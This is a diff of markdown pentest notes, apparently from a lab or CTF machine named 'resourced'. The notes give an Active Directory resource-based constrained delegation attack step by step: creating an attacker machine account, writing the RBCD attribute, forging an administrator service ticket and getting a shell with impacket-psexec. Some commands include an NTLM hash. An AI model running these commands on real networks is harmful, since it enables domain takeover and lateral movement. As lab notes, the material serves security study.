@@ -160,9 +160,16 @@ Identity(from)        : resourced\L.Livingstone
 ```
 Bloodhound showing GenericAll privileges on the Domain Controller  
 ![image](https://github.com/user-attachments/assets/8a75dfbe-58a3-44a6-a962-dd34daf4b465)
+Create a machine account we control
 ```
 impacket-addcomputer -computer-name 'evilpc$' -computer-pass 'h4x' corp.com/mary -hashes :942f15864b02fdee9f742616ea1eb778
-impacket-rbcd -action write -delegate-to "target$" -delegate-from "evilpc$" corp.com/mary -hashes :942f15864b02fdee9f742616ea1eb778
+```
+Write RBCD attribute over target,let target trust evilpc$
+```
+python3 rbcd.py -action write -delegate-to "target$" -delegate-from "evilpc$" -dc-ip dc_ip corp.com/lowpriv:pwd
+-delegate-from machine account we control
+-delegate-to 目标机器账号(要攻击的机器)
+```
 impacket-getST -spn cifs/target.corp.com -impersonate administrator 'corp.com/evilpc$:h4x' -dc-ip dc_ip
 export KRB5CCNAME = path_to_Administrator@cifs_resourcedc.resourced.local@RESOURCED.LOCAL.ccache
 impacket-psexec administrator@target.corp.com -k -no-pass
